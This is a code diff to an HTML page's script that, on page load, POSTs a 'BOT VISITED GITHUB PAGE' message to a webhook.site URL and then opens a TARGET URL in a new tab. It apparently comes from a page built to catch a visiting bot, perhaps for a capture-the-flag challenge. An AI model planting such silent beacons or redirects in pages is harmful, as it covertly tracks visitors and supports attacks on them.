@@ -14,22 +14,30 @@
 
     const PREFIX = "";
 
-    fetch(
-      "https://webhook.site/68c5d45b-11db-4a5c-9e4d-84a4227bce78",
-      {
-        method: "POST",
-        mode: "no-cors",
-        headers: {
-          "Content-Type": "text/plain"
-        },
-        body: "BOT VISITED GITHUB PAGE"
+    async function run() {
+      try {
+        await fetch(
+          "https://webhook.site/68c5d45b-11db-4a5c-9e4d-84a4227bce78",
+          {
+            method: "POST",
+            mode: "no-cors",
+            headers: {
+              "Content-Type": "text/plain"
+            },
+            body: "BOT VISITED GITHUB PAGE"
+          }
+        );
+      } catch (e) {
+        console.log("Webhook error:", e);
       }
-    );
 
-    window.open(
-      TARGET + encodeURIComponent(PREFIX),
-      "_blank"
-    );
+      window.open(
+        TARGET + encodeURIComponent(PREFIX),
+        "_blank"
+      );
+    }
+
+    run();
   </script>
 </body>
 </html>
